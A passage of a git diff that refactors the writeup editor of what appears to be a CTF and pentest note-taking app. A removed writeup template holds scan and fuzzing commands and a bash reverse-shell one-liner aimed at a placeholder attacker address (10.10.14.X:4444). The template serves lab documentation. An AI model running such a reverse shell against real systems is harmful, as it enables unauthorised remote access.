@@ -1,25 +1,20 @@
 import { ScrollFade } from '../common/ScrollFade';
-import React, { useState, useEffect, useMemo, useRef, useDeferredValue } from 'react';
+import React, { useState, useEffect, useMemo, useRef, useCallback } from 'react';
 import { computeWriteupReadiness } from '../../utils/writeupReadiness';
 import { useParams, useNavigate } from 'react-router-dom';
-import { m, AnimatePresence } from 'framer-motion';
-import { TACTICAL_SPRING } from '../../utils/motionTokens';
+import { AnimatePresence } from 'framer-motion';
 import { confirmAction } from '../../store/useConfirmStore';
-import { 
+import {
   FileText,
   ChevronDown,
-  Circle, 
-  Download, 
-  Copy, 
-  Check, 
-  RotateCcw, 
+  Circle,
+  Download,
+  Copy,
+  Check,
+  RotateCcw,
   Code,
-  Eye,
   BookOpen,
   Printer,
-  X,
-  Search,
-  Plus,
   Globe,
   Lock,
   ListChecks,
@@ -35,13 +30,12 @@ import {
   Crown,
   Sparkles,
   Heading2,
-  Heading3
+  Heading3,
 } from 'lucide-react';
 import { useCtfStore, BRAND_THEMES } from '../../store/useCtfStore';
 import { useMediaQuery, PHONE_QUERY } from '../../hooks/useMediaQuery';
 import { useToastStore } from '../../store/useToastStore';
 import { useShallow } from 'zustand/react/shallow';
-import { Machine } from '../../types';
 import { playCyberSound, interpolateCommand, safeCopyToClipboard } from '../../utils/helpers';
 import { downloadWriteupHtml } from '../../utils/writeupHtmlExporter';
 import { sanitizeFilename } from '../../utils/workspaceStorage';
@@ -54,244 +48,35 @@ import type { OverflowItem } from '../common/PageHeader';
 import { OverflowMenu } from '../common/OverflowMenu';
 import { Tooltip } from '../common/Tooltip';
 import { EmptyState } from '../common/EmptyState';
-import { INLINE_TOKEN_REGEX } from '../../utils/backlinks';
-import { IMAGE_URL_SCHEME, compressToWebp, getImage, newImageId, putImage } from '../../utils/imageStore';
+import { IMAGE_URL_SCHEME, compressToWebp, newImageId, putImage } from '../../utils/imageStore';
 import { buildLabSummaryMarkdown } from '../../utils/labMarkdownSummary';
 import { BacklinksPanel, buildBacklinkDocs, getBacklinks } from './BacklinksPanel';
 import { inlineIndexedDbImages } from '../../utils/imageExportInliner';
-import { ObsidianMarkdownBody } from '../cheatsheet/ObsidianMarkdownBody';
+import {
+  computeMarkdownStats,
+  NmapPopoverPanel,
+  SnippetsPopoverPanel,
+  useToolbarPopoverDismiss,
+} from '../markdown/MarkdownToolPopovers';
+import {
+  DeferredMarkdownPreviewPane,
+  generateWriteupTemplate,
+  WriteupQuickRefDrawer,
+} from './WriteupStudioPanels';
 import { isPlaceholderIp } from '../../utils/ipInput';
 import { resolveMachineTargetIp } from '../../hooks/useActiveTargetIp';
 
-const IMAGE_ID_REGEX = /zerobox-img:\/\/([A-Za-z0-9_-]+)/g;
+export const computeWriteupTelemetry = computeMarkdownStats;
 
-/** Resolved object URL per image id; null = not found in the store, absent = still loading. */
-type ImageUrlMap = ReadonlyMap<string, string | null>;
-
-/**
- * Resolves `zerobox-img://` ids in the Markdown to object URLs. Every URL created for an id set is
- * revoked when the set changes or the component unmounts.
- */
-const useResolvedImageUrls = (content: string, profileId: string): ImageUrlMap => {
-  const idsKey = useMemo(() => {
-    if (!content.includes(IMAGE_URL_SCHEME)) return '';
-    return Array.from(new Set(Array.from(content.matchAll(IMAGE_ID_REGEX), (m) => m[1]))).sort().join(',');
-  }, [content]);
-  const [urls, setUrls] = useState<ImageUrlMap>(() => new Map());
-
-  useEffect(() => {
-    if (!idsKey) {
-      setUrls((prev) => (prev.size === 0 ? prev : new Map()));
-      return;
-    }
-    let cancelled = false;
-    const created: string[] = [];
-    (async () => {
-      const next = new Map<string, string | null>();
-      for (const id of idsKey.split(',')) {
-        try {
-          const blob = await getImage(profileId, id);
-          if (cancelled) return;
-          if (blob) {
-            const url = URL.createObjectURL(blob);
-            created.push(url);
-            next.set(id, url);
-          } else {
-            next.set(id, null);
-          }
-        } catch {
-          if (cancelled) return;
-          next.set(id, null);
-        }
-      }
-      if (!cancelled) setUrls(next);
-    })();
-    return () => {
-      cancelled = true;
-      created.forEach((u) => URL.revokeObjectURL(u));
-    };
-  }, [idsKey, profileId]);
-
-  return urls;
-};
-
-export const renderInlineMarkdown = (text: string, keyPrefix: string | number): React.ReactNode => {
-  if (!text) return text;
-
-  // Fast path if text has no markdown formatting characters
-  if (!text.includes('[[') && !text.includes('`') && !text.includes('*') && !text.includes('_') && !text.includes('[')) {
-    return text;
-  }
-
-  // Tokenize: wikilinks, inline code, bold (** or __), links [text](url), italic (* or _)
-  const parts = text.split(INLINE_TOKEN_REGEX);
-
-  return parts.map((part, i) => {
-    if (!part) return null;
-    const subKey = `${keyPrefix}-inl-${i}`;
-
-    // Wikilink
-    if (part.startsWith('[[') && part.endsWith(']]')) {
-      const raw = part.slice(2, -2);
-      const [target, alias] = raw.split('|');
-      return (
-        <span
-          key={subKey}
-          className="inline-flex items-center gap-1 px-1.5 py-0.5 rounded bg-surface-sunken border border-subtle text-secondary text-[11px] font-medium mx-0.5"
-          title={`Wikilink: ${target.trim()}`}
-        >
-          <BookOpen className="w-2.5 h-2.5 inline" />
-          {alias ? alias.trim() : target.trim()}
-        </span>
-      );
-    }
-
-    // Inline code
-    if (part.startsWith('`') && part.endsWith('`') && part.length >= 2) {
-      return (
-        <code
-          key={subKey}
-          className="px-1.5 py-0.5 rounded bg-surface-card border border-subtle font-mono text-[11px] text-primary mx-0.5"
-        >
-          {part.slice(1, -1)}
-        </code>
-      );
-    }
-
-    // Bold (** or __)
-    if (
-      (part.startsWith('**') && part.endsWith('**') && part.length >= 4) ||
-      (part.startsWith('__') && part.endsWith('__') && part.length >= 4)
-    ) {
-      return (
-        <strong key={subKey} className="font-semibold text-primary">
-          {part.slice(2, -2)}
-        </strong>
-      );
-    }
-
-    // Link [text](url)
-    const linkMatch = part.match(/^\[([^\]]+)\]\((https?:\/\/[^\s)]+)\)$/);
-    if (linkMatch) {
-      return (
-        <a
-          key={subKey}
-          href={linkMatch[2]}
-          target="_blank"
-          rel="noopener noreferrer"
-          className="text-accent hover:underline inline-flex items-center gap-0.5 font-medium"
-        >
-          {linkMatch[1]}
-        </a>
-      );
-    }
-
-    // Italic (* or _)
-    if (
-      (part.startsWith('*') && part.endsWith('*') && part.length >= 2) ||
-      (part.startsWith('_') && part.endsWith('_') && part.length >= 2)
-    ) {
-      return (
-        <em key={subKey} className="italic text-secondary">
-          {part.slice(1, -1)}
-        </em>
-      );
-    }
-
-    return part;
-  });
-};
-
-interface DeferredMarkdownPreviewPaneProps {
-  content: string;
-  targetIp?: string;
-}
-
-const DeferredMarkdownPreviewPane: React.FC<DeferredMarkdownPreviewPaneProps> = React.memo(({ content, targetIp }) => {
-  const deferredContent = useDeferredValue(content);
-  const isStale = deferredContent !== content;
-
-  const profileId = useCtfStore((s) => s.currentProfileId) || 'guest';
-  const globalVars = useCtfStore((s) => s.globalVars);
-  const soundEnabled = useCtfStore((s) => s.soundEnabled);
-  const imageUrls = useResolvedImageUrls(deferredContent, profileId);
-
-  const headings = useMemo(() => {
-    return deferredContent
-      .split('\n')
-      .filter((l) => l.startsWith('## '))
-      .map((l) => l.replace('## ', '').trim())
-      .slice(0, 6);
-  }, [deferredContent]);
-
-  const { frontmatter, bodyContent } = useMemo(() => {
-    const match = /^---\r?\n([\s\S]*?)\r?\n---\r?\n?/.exec(deferredContent);
-    if (!match) return { frontmatter: '', bodyContent: deferredContent };
-    return { frontmatter: match[1], bodyContent: deferredContent.slice(match[0].length) };
-  }, [deferredContent]);
-
-  return (
-    <div
-      className={`flex flex-col rounded-xl border border-subtle bg-surface-card machined-edge-subtle overflow-hidden transition-opacity duration-150 ${isStale ? 'opacity-85' : 'opacity-100'}`}
-      style={{ contain: 'content' }}
-    >
-      <div className="flex flex-wrap items-center justify-between gap-2 border-b border-subtle px-4 py-2.5 bg-surface-sunken text-xs">
-        <span className="font-semibold text-primary flex items-center gap-2">
-          <Eye className="w-4 h-4 text-accent" /> Preview
-        </span>
-        <div className="flex items-center gap-1.5 flex-wrap">
-          {headings.length > 0 && (
-            <ScrollFade tabIndex={0} role="region" aria-label="Preview outline" className="hidden min-w-0 max-w-[26rem] items-center gap-1 xl:flex">
-              {headings.map((h, i) => (
-                <span
-                  key={i}
-                  className="px-1.5 py-0.5 rounded bg-surface-card border border-subtle text-[11px] text-secondary whitespace-nowrap flex-shrink-0"
-                  title={h}
-                >
-                  {h}
-                </span>
-              ))}
-            </ScrollFade>
-          )}
-          {isStale && (
-            <span className="text-[11px] px-1.5 py-0.5 rounded bg-surface-card text-muted border border-subtle">
-              Syncing
-            </span>
-          )}
-        </div>
-      </div>
-
-      {/* eslint-disable-next-line jsx-a11y/no-noninteractive-tabindex -- scrollable region must be keyboard-focusable */}
-      <div tabIndex={0} role="region" aria-label="Rendered markdown preview" className="flex-1 p-5 overflow-y-auto max-h-[calc(100vh-280px)] bg-surface-card">
-        {frontmatter && (
-          <details className="mb-4 rounded-lg border border-subtle bg-surface-sunken text-xs">
-            <summary className="flex min-h-8 cursor-pointer select-none items-center gap-1.5 px-3 font-medium text-secondary hover:text-primary">
-              Frontmatter ({frontmatter.split('\n').filter((l) => l.trim()).length} fields)
-            </summary>
-            <pre className="overflow-x-auto whitespace-pre-wrap break-all border-t border-subtle px-3 py-2 font-mono text-[11px] text-secondary">{frontmatter}</pre>
-          </details>
-        )}
-        <ObsidianMarkdownBody
-          content={bodyContent}
-          imageUrls={imageUrls}
-          globalVars={globalVars}
-          soundEnabled={soundEnabled}
-          fontSize="sm"
-          targetIp={targetIp}
-        />
-      </div>
-    </div>
-  );
-});
-
-export const computeWriteupTelemetry = (text: string) => {
-  const trimmed = text.trim();
-  return {
-    chars: text.length,
-    words: trimmed ? trimmed.split(/\s+/).length : 0,
-    lines: text.split('\n').length,
-  };
-};
+const WRITEUP_QUICK_TOOLS = [
+  { id: 'h2', snippet: '\n## Section Heading\n', title: 'Insert H2 Heading', Icon: Heading2 },
+  { id: 'h3', snippet: '\n### Subheading\n', title: 'Insert H3 Heading', Icon: Heading3 },
+  { id: 'bold', snippet: '**bold**', title: 'Bold', Icon: Bold },
+  { id: 'bash', snippet: '\n```bash\n# Command\n```\n', title: 'Insert Bash Code Block', Icon: Terminal, iconClass: 'text-accent', desktopLabel: 'Bash' },
+  { id: 'table', snippet: '\n| Port | Service | Version | Notes |\n| :--- | :--- | :--- | :--- |\n| 80/tcp | http | Apache | Enumerate |\n', title: 'Insert Markdown Table', Icon: Table },
+  { id: 'todo', snippet: '\n- [ ] Task item\n', title: 'Insert Checklist', Icon: CheckSquare },
+  { id: 'callout', snippet: '\n> [!NOTE] Tactical Observation\n> Detail critical finding here\n', title: 'Insert Obsidian Callout', Icon: AlertTriangle, iconClass: 'text-callout-warn-fg', desktopLabel: 'Callout' },
+] as const;
 
 /**
  * Machine the studio opens on: the route id (`/writeup/:id`) wins outright; otherwise the active
@@ -372,12 +157,14 @@ export const WriteupStudio: React.FC = () => {
       ? 'editor'
       : 'split'
   );
-  const [nmapPopoverOpen, setNmapPopoverOpen] = useState(false);
+  const [activeToolbarPopover, setActiveToolbarPopover] = useState<'nmap' | 'snippets' | null>(null);
   const [rawNmapText, setRawNmapText] = useState('');
-  const [snippetPopoverOpen, setSnippetPopoverOpen] = useState(false);
   const [snippetQuery, setSnippetQuery] = useState('');
+  const toolbarRef = useRef<HTMLDivElement>(null);
   const fileInputRef = useRef<HTMLInputElement>(null);
   const targetSelectorRef = useRef<HTMLDivElement>(null);
+  const closeToolbarPopover = useCallback(() => setActiveToolbarPopover(null), []);
+  useToolbarPopoverDismiss(toolbarRef, activeToolbarPopover !== null, closeToolbarPopover);
 
   // Debounce search query by 150ms to maintain 120 FPS
   useEffect(() => {
@@ -399,19 +186,6 @@ export const WriteupStudio: React.FC = () => {
     return searchCptsNotes(debouncedSearch, 'ALL', null, userNotePool).slice(0, 20);
   }, [debouncedSearch, selectedMachine, userNotePool]);
 
-  const filteredSnippets = useMemo(() => {
-    const q = snippetQuery.trim().toLowerCase();
-    if (!q) return cheatsheets.slice(0, 8);
-    return cheatsheets
-      .filter(
-        (c) =>
-          c.title.toLowerCase().includes(q) ||
-          c.commandTemplate.toLowerCase().includes(q) ||
-          c.category.toLowerCase().includes(q)
-      )
-      .slice(0, 8);
-  }, [cheatsheets, snippetQuery]);
-
   const handleInsertNote = (note: CptsNoteEntry) => {
     if (!selectedMachine) return;
     const targetVars = { ...globalVars, targetIp: resolveMachineTargetIp(selectedMachine, globalVars.targetIp) };
@@ -425,102 +199,6 @@ export const WriteupStudio: React.FC = () => {
     setEditorContent(updated);
     updateMachine(selectedMachine.id, { writeupMarkdown: updated });
     if (soundEnabled) playCyberSound('root');
-  };
-
-  // Generate standardized template with YAML frontmatter for Obsidian / GitBook
-  const generateTemplate = (m: Machine): string => {
-    const today = new Date().toISOString().slice(0, 10);
-    const tagsList = m.tags.length > 0 ? m.tags.join(', ') : 'ctf, pentest, writeup';
-
-    return `---
-title: "${m.platform || 'CTF'} Writeup - ${m.name}"
-target_ip: "${m.ip}"
-platform: "${m.platform}"
-os: "${m.os}"
-difficulty: "${m.difficulty}"
-status: "${m.status}"
-user_flag: "${m.userFlag || 'FLAG{...}'}"
-root_flag: "${m.rootFlag || 'FLAG{...}'}"
-time_spent: "${Math.round(m.timeSpentSeconds / 60)} minutes"
-tags: [${tagsList}]
-date: "${today}"
-author: "ZeroBox Operator"
----
-
-# ${m.name} - Writeup & Penetration Testing Report
-**Target IP:** \`${m.ip}\` | **OS:** ${m.os} | **Platform:** ${m.platform} | **Difficulty:** ${m.difficulty}
-
----
-
-## 1. Executive Summary & Difficulty Breakdown
-- **Initial Foothold Vector:** [Brief summary of initial vulnerability, e.g. SQL Injection / LFI / Deserialization]
-- **Privilege Escalation Vector:** [Brief summary of root escalation, e.g. SUID binary / Sudo misconfiguration / ADCS]
-- **Perceived Rating:** ${m.difficulty} (Official) vs ${m.perceivedDifficulty || m.difficulty} (Perceived)
-
----
-
-## 2. Reconnaissance & Nmap Scan Results
-### TCP All-Ports Scan
-\`\`\`bash
-# Fast SYN and Service Version Detection
-nmap -sC -sV -Pn --min-rate 2000 -oN nmap_quick.txt ${m.ip}
-\`\`\`
-
-### Discovered Services:
-| Port | Service | Version | Notes / Attack Surface |
-| :--- | :--- | :--- | :--- |
-| 22/tcp | ssh | OpenSSH 8.4p1 | Check banner & key auth |
-| 80/tcp | http | Apache 2.4.41 | Enumerate vhosts & endpoints |
-
-### Web Directory & Endpoint Fuzzing
-\`\`\`bash
-ffuf -w /usr/share/seclists/Discovery/Web-Content/raft-medium-directories.txt -u http://${m.ip}/FUZZ -ac
-\`\`\`
-
----
-
-## 3. Vulnerability Analysis & Foothold Exploitation
-### Discovery:
-[Detail the attack vector found during enumeration]
-
-### Exploitation Proof-of-Concept:
-\`\`\`bash
-# Reverse Shell or Exploit Execution
-bash -i >& /dev/tcp/10.10.14.X/4444 0>&1
-\`\`\`
-
-### User Flag Loot:
-\`\`\`bash
-cat /home/*/user.txt
-# Flag: ${m.userFlag || 'FLAG{...}'}
-\`\`\`
-
----
-
-## 4. Privilege Escalation & Proof of Concept
-### Internal Enumeration:
-- [ ] Run LinPEAS / WinPEAS automated audit
-- [ ] Check SUID / Sudo permissions (\`sudo -l\`)
-\`\`\`bash
-sudo -l
-\`\`\`
-
-### Root Escalation:
-[Explain escalation path step by step]
-
-### Root / System Flag:
-\`\`\`bash
-cat /root/root.txt
-# Flag: ${m.rootFlag || 'FLAG{...}'}
-\`\`\`
-
----
-
-## 5. Post-Exploitation Loot & Lessons Learned
-- **Key Takeaway 1:** Always inspect source comments for credential leaks.
-- **Key Takeaway 2:** Validate wildcard expansions in scheduled crontabs.
-- **Mitigation:** Patch vulnerable services, restrict sudoers configuration, and apply least privilege principles.
-`;
   };
 
   // Debounce refs for fluid, 120 FPS typing in the editor
@@ -563,7 +241,7 @@ cat /root/root.txt
 
     if (isDeepStorageLoaded && !selectedMachine.writeupMarkdown) {
       flushDebouncedSave();
-      const tmpl = generateTemplate(selectedMachine);
+      const tmpl = generateWriteupTemplate(selectedMachine);
       // Show the template without saving it: opening a machine must not count as an unexported change.
       // The first edit or insert saves the full editor content (template included).
       editorContentRef.current = tmpl;
@@ -574,10 +252,31 @@ cat /root/root.txt
 
   const telemetry = useMemo(() => computeWriteupTelemetry(editorContent), [editorContent]);
 
+  // Memoize the baseline template independently of editorContent / writeupMarkdown so typing does not regenerate it.
+  const selectedTagsKey = selectedMachine ? selectedMachine.tags.join(',') : '';
+  const machineTemplate = useMemo(
+    () => (selectedMachine ? generateWriteupTemplate(selectedMachine) : ''),
+    // eslint-disable-next-line react-hooks/exhaustive-deps -- intentionally keyed on template fields, excluding writeupMarkdown
+    [
+      selectedMachine?.id,
+      selectedMachine?.name,
+      selectedMachine?.ip,
+      selectedMachine?.os,
+      selectedMachine?.platform,
+      selectedMachine?.difficulty,
+      selectedMachine?.perceivedDifficulty,
+      selectedMachine?.status,
+      selectedMachine?.userFlag,
+      selectedMachine?.rootFlag,
+      selectedMachine?.timeSpentSeconds,
+      selectedTagsKey,
+    ],
+  );
+
   // Writeup Completeness & Quality Readiness Meter
   const readiness = useMemo(
-    () => computeWriteupReadiness(editorContent, selectedMachine ? generateTemplate(selectedMachine) : ''),
-    [editorContent, selectedMachine],
+    () => computeWriteupReadiness(editorContent, machineTemplate),
+    [editorContent, machineTemplate],
   );
 
   const handleEditorChange = (e: React.ChangeEvent<HTMLTextAreaElement>) => {
@@ -762,7 +461,7 @@ cat /root/root.txt
       tone: 'danger',
     });
     if (ok) {
-      const tmpl = generateTemplate(selectedMachine);
+      const tmpl = machineTemplate || generateWriteupTemplate(selectedMachine);
       setEditorContent(tmpl);
       updateMachine(selectedMachine.id, { writeupMarkdown: tmpl });
       if (soundEnabled) playCyberSound('root');
@@ -790,7 +489,7 @@ cat /root/root.txt
     document.body.appendChild(link);
     link.click();
     document.body.removeChild(link);
-    URL.revokeObjectURL(url);
+    setTimeout(() => URL.revokeObjectURL(url), 1000);
     if (soundEnabled) playCyberSound('root');
   };
 
@@ -1114,99 +813,17 @@ cat /root/root.txt
 
       {/* Field Manual Quick Reference Drawer */}
       <AnimatePresence initial={false}>
-      {cptsDrawerOpen && hasUserNotes && (
-        <m.div
-          key="cpts-drawer"
-          initial={{ opacity: 0, y: -8 }}
-          animate={{ opacity: 1, y: 0, transition: TACTICAL_SPRING }}
-          exit={{ opacity: 0, y: -8, transition: { duration: 0.14, ease: 'easeOut' } }}
-          className="p-4 rounded-xl border border-subtle bg-surface-elevated machined-edge-subtle space-y-3 font-sans">
-          <div className="flex items-center justify-between border-b border-subtle pb-2.5">
-            <div className="flex items-center gap-2">
-              <BookOpen className="w-4 h-4 text-muted" />
-              <span className="font-semibold text-primary text-xs">
-                Quick reference from your notes
-              </span>
-              <span className="text-xs px-2 py-0.5 rounded bg-surface-sunken text-muted border border-subtle font-mono tabular-nums">
-                {matchingNotes.length} matches (max 20)
-              </span>
-            </div>
-
-            <button aria-label="Close quick reference"
-              type="button"
-              onClick={() => setCptsDrawerOpen(false)}
-              className="p-1 max-sm:p-3 rounded text-muted hover:text-primary cursor-pointer active:scale-[0.97]"
-            >
-              <X className="w-4 h-4" />
-            </button>
-          </div>
-
-          <div className="relative">
-            <Search className="w-3.5 h-3.5 text-muted absolute left-3 top-2.5" />
-            <input
-              type="text"
-              id="writeup-notes-search"
-              name="writeup-notes-search"
-              aria-label="Search your notes and commands"
-              value={cptsSearch}
-              onChange={(e) => setCptsSearch(e.target.value)}
-              placeholder="Search notes and commands (kerberoast, suid, lfi, bloodhound)..."
-              className="w-full bg-surface-sunken border border-strong rounded-lg pl-8 pr-3 py-1.5 text-xs text-primary placeholder:text-muted focus:outline-none focus:border-accent"
-            />
-          </div>
-
-          {/* eslint-disable-next-line jsx-a11y/no-noninteractive-tabindex -- scrollable region must be keyboard-focusable */}
-          <div tabIndex={0} role="region" aria-label="Matching notes" className="grid grid-cols-1 md:grid-cols-2 lg:grid-cols-3 gap-3 max-h-72 overflow-y-auto pr-1">
-            {matchingNotes.length === 0 ? (
-              <div className="col-span-full p-4 text-center text-xs text-muted">
-                No matching notes found.
-              </div>
-            ) : (
-              matchingNotes.map((note) => (
-                <div
-                  key={note.id}
-                  className="p-3 rounded-lg bg-surface-sunken border border-subtle hover:border-strong transition-colors space-y-2 flex flex-col justify-between"
-                >
-                  <div className="space-y-1">
-                    <div className="flex items-center justify-between gap-1">
-                      <span className="font-semibold text-primary text-xs truncate" title={note.title}>
-                        {note.title}
-                      </span>
-                      <span className="text-[11px] px-1.5 py-0.5 rounded bg-surface-card text-muted border border-subtle flex-shrink-0">
-                        {note.difficulty}
-                      </span>
-                    </div>
-                    <div className="text-[11px] text-muted line-clamp-2">
-                      {note.summary || note.subCategory}
-                    </div>
-                  </div>
-
-                  {note.commands && note.commands.length > 0 && (
-                    <div className="p-1.5 rounded bg-surface-inverse border border-inverse font-mono text-[11px] text-on-inverse truncate">
-                      {interpolateCommand(note.commands[0], { ...globalVars, targetIp: resolveMachineTargetIp(selectedMachine, globalVars.targetIp) })}
-                    </div>
-                  )}
-
-                  <div className="flex items-center justify-between gap-2 pt-1 border-t border-subtle">
-                    <span className="text-[11px] text-muted truncate">
-                      {note.category}
-                    </span>
-                    <button
-                      type="button"
-                      onClick={() => handleInsertNote(note)}
-                      className="flex items-center gap-1 px-2.5 py-1 max-sm:py-2.5 rounded bg-surface-card hover:bg-surface-hover border border-subtle text-secondary hover:text-primary text-xs font-medium transition-colors cursor-pointer active:scale-[0.97]"
-                      title="Insert this note and commands into active writeup"
-                    >
-                      <Plus className="w-3 h-3" />
-                      <span>Insert</span>
-                    </button>
-                  </div>
-                </div>
-              ))
-            )}
-          </div>
-        </m.div>
-      )}
+        {cptsDrawerOpen && hasUserNotes && (
+          <WriteupQuickRefDrawer
+            search={cptsSearch}
+            onSearchChange={setCptsSearch}
+            matchingNotes={matchingNotes}
+            selectedMachine={selectedMachine}
+            globalVars={globalVars}
+            onInsertNote={handleInsertNote}
+            onClose={() => setCptsDrawerOpen(false)}
+          />
+        )}
       </AnimatePresence>
 
       {/* Dual-Pane Editor Workspace or HTB ToS Active Target Lockout */}
@@ -1237,34 +854,24 @@ cat /root/root.txt
                 </div>
 
                 {/* Tactical Writeup Authoring Toolbar (single compact row on desktop split & scrolling row on phones) */}
-                <div className="relative">
+                <div ref={toolbarRef} className="relative">
                 <ScrollFade
                   data-testid="writeup-editor-toolbar"
                   className="flex flex-nowrap items-center gap-0.5 px-2 py-1 bg-surface-sunken/70 border-b border-subtle text-[11px] md:flex-wrap md:overflow-visible [&>*]:flex-shrink-0 [&>*]:whitespace-nowrap"
                 >
-                  <button type="button" onClick={() => insertAtCursor('\n## Section Heading\n')} className={miniToolBtn} title="Insert H2 Heading" aria-label="Insert H2 Heading">
-                    <Heading2 className="w-3.5 h-3.5" aria-hidden="true" />
-                  </button>
-                  <button type="button" onClick={() => insertAtCursor('\n### Subheading\n')} className={miniToolBtn} title="Insert H3 Heading" aria-label="Insert H3 Heading">
-                    <Heading3 className="w-3.5 h-3.5" aria-hidden="true" />
-                  </button>
-                  <button type="button" onClick={() => insertAtCursor('**bold**')} className={miniToolBtn} title="Bold" aria-label="Bold">
-                    <Bold className="w-3.5 h-3.5" aria-hidden="true" />
-                  </button>
-                  <button type="button" onClick={() => insertAtCursor('\n```bash\n# Command\n```\n')} className={miniToolBtn} title="Insert Bash Code Block" aria-label="Insert Bash Code Block">
-                    <Terminal className="w-3.5 h-3.5 text-accent" aria-hidden="true" />
-                    <span className="hidden 2xl:inline">Bash</span>
-                  </button>
-                  <button type="button" onClick={() => insertAtCursor('\n| Port | Service | Version | Notes |\n| :--- | :--- | :--- | :--- |\n| 80/tcp | http | Apache | Enumerate |\n')} className={miniToolBtn} title="Insert Markdown Table" aria-label="Insert Markdown Table">
-                    <Table className="w-3.5 h-3.5" aria-hidden="true" />
-                  </button>
-                  <button type="button" onClick={() => insertAtCursor('\n- [ ] Task item\n')} className={miniToolBtn} title="Insert Checklist" aria-label="Insert Checklist">
-                    <CheckSquare className="w-3.5 h-3.5" aria-hidden="true" />
-                  </button>
-                  <button type="button" onClick={() => insertAtCursor('\n> [!NOTE] Tactical Observation\n> Detail critical finding here\n')} className={miniToolBtn} title="Insert Obsidian Callout" aria-label="Insert Obsidian Callout">
-                    <AlertTriangle className="w-3.5 h-3.5 text-callout-warn-fg" aria-hidden="true" />
-                    <span className="hidden 2xl:inline">Callout</span>
-                  </button>
+                  {WRITEUP_QUICK_TOOLS.map((tool) => (
+                    <button
+                      key={tool.id}
+                      type="button"
+                      onClick={() => insertAtCursor(tool.snippet)}
+                      className={miniToolBtn}
+                      title={tool.title}
+                      aria-label={tool.title}
+                    >
+                      <tool.Icon className={`w-3.5 h-3.5 ${'iconClass' in tool ? tool.iconClass : ''}`} aria-hidden="true" />
+                      {'desktopLabel' in tool && <span className="hidden 2xl:inline">{tool.desktopLabel}</span>}
+                    </button>
+                  ))}
 
                   <div className="w-px h-3.5 bg-subtle mx-1" />
 
@@ -1316,7 +923,8 @@ cat /root/root.txt
                   <div className="md:relative">
                     <button
                       type="button"
-                      onClick={() => setNmapPopoverOpen((p) => !p)}
+                      onClick={() => setActiveToolbarPopover((p) => (p === 'nmap' ? null : 'nmap'))}
+                      aria-expanded={activeToolbarPopover === 'nmap'}
                       data-testid="writeup-nmap-btn"
                       className="inline-flex items-center gap-1 px-1.5 py-0.5 min-h-6 rounded border border-subtle bg-surface-card text-secondary hover:text-primary hover:bg-surface-hover text-[10px] font-semibold cursor-pointer"
                       title="Paste raw Nmap output and convert to Markdown table"
@@ -1324,45 +932,29 @@ cat /root/root.txt
                       <Radar className="w-3 h-3 text-callout-success-fg" aria-hidden="true" />
                       <span>Nmap</span>
                     </button>
-                    {nmapPopoverOpen && (
-                      <div className="absolute left-0 top-full mt-1 w-72 p-2.5 rounded-lg bg-surface-card border border-strong shadow-2xl z-50 space-y-2">
-                        <div className="flex items-center justify-between">
-                          <span className="text-[10px] font-semibold text-callout-success-fg uppercase">Paste Raw Nmap</span>
-                          <button type="button" onClick={() => setNmapPopoverOpen(false)} className="text-muted hover:text-primary cursor-pointer">
-                            <X className="w-3 h-3" />
-                          </button>
-                        </div>
-                        <textarea
-                          value={rawNmapText}
-                          onChange={(e) => setRawNmapText(e.target.value)}
-                          placeholder={"22/tcp open ssh OpenSSH 8.9\n80/tcp open http Apache 2.4"}
-                          aria-label="Raw Nmap output"
-                          rows={4}
-                          className="w-full p-2 rounded border border-subtle bg-surface-sunken font-mono text-[10px] text-primary"
-                        />
-                        <button
-                          type="button"
-                          disabled={!rawNmapText.trim()}
-                          onClick={() => {
-                            const rows: string[] = [];
-                            for (const line of rawNmapText.split(/\r?\n/)) {
-                              const m = line.trim().match(/^(\d+)\/(tcp|udp)\s+(open|filtered)\s+(\S+)(?:\s+(.*))?$/i);
-                              if (m) {
-                                rows.push(`| ${m[1]}/${m[2]} | ${m[4]} | ${(m[5] || '-').trim()} | Enumerate banner & CVEs |`);
-                              }
-                            }
-                            if (rows.length > 0) {
-                              insertAtCursor(`\n### Nmap Scan Results\n| Port | Service | Version | Notes |\n| :--- | :--- | :--- | :--- |\n${rows.join('\n')}\n`);
-                              setRawNmapText('');
-                              setNmapPopoverOpen(false);
-                              useToastStore.getState().addToast({ type: 'success', message: `Inserted ${rows.length} ports into writeup` });
-                            }
-                          }}
-                          className="w-full h-7 rounded bg-callout-success-bg border border-callout-success-border text-callout-success-fg font-semibold text-[11px] cursor-pointer disabled:opacity-40"
-                        >
-                          Convert & Insert
-                        </button>
-                      </div>
+                    {activeToolbarPopover === 'nmap' && (
+                      <NmapPopoverPanel
+                        value={rawNmapText}
+                        onChange={setRawNmapText}
+                        onClose={closeToolbarPopover}
+                        title="Paste Raw Nmap"
+                        submitLabel="Convert & Insert"
+                        closeStyle="icon"
+                        widthClass="w-72"
+                        parseOptions={{
+                          heading: '### Nmap Scan Results',
+                          notesHeader: 'Notes',
+                          withTacticalHints: false,
+                        }}
+                        onSubmit={({ rows, tableMarkdown }) => {
+                          if (rows.length > 0) {
+                            insertAtCursor(tableMarkdown);
+                            setRawNmapText('');
+                            closeToolbarPopover();
+                            useToastStore.getState().addToast({ type: 'success', message: `Inserted ${rows.length} ports into writeup` });
+                          }
+                        }}
+                      />
                     )}
                   </div>
 
@@ -1370,7 +962,8 @@ cat /root/root.txt
                   <div className="md:relative">
                     <button
                       type="button"
-                      onClick={() => setSnippetPopoverOpen((p) => !p)}
+                      onClick={() => setActiveToolbarPopover((p) => (p === 'snippets' ? null : 'snippets'))}
+                      aria-expanded={activeToolbarPopover === 'snippets'}
                       data-testid="writeup-snippets-btn"
                       className="inline-flex items-center gap-1 px-1.5 py-0.5 min-h-6 rounded border border-subtle bg-surface-card text-secondary hover:text-primary hover:bg-surface-hover text-[10px] font-semibold cursor-pointer"
                       title={`Drop command from ${cheatsheets.length} Cheatsheets`}
@@ -1378,38 +971,25 @@ cat /root/root.txt
                       <Sparkles className="w-3 h-3 text-accent" aria-hidden="true" />
                       <span>Snippets</span>
                     </button>
-                    {snippetPopoverOpen && (
-                      <div className="absolute right-0 top-full mt-1 w-72 p-2 rounded-lg bg-surface-card border border-strong shadow-2xl z-50 space-y-1.5">
-                        <input
-                          type="text"
-                          value={snippetQuery}
-                          onChange={(e) => setSnippetQuery(e.target.value)}
-                          placeholder={`Search ${cheatsheets.length} commands...`}
-                          // eslint-disable-next-line jsx-a11y/no-autofocus -- snippet search opened on demand
-                          autoFocus
-                          className="w-full h-7 px-2 rounded border border-subtle bg-surface-sunken text-[11px] text-primary"
-                        />
-                        <div className="max-h-48 overflow-y-auto space-y-0.5">
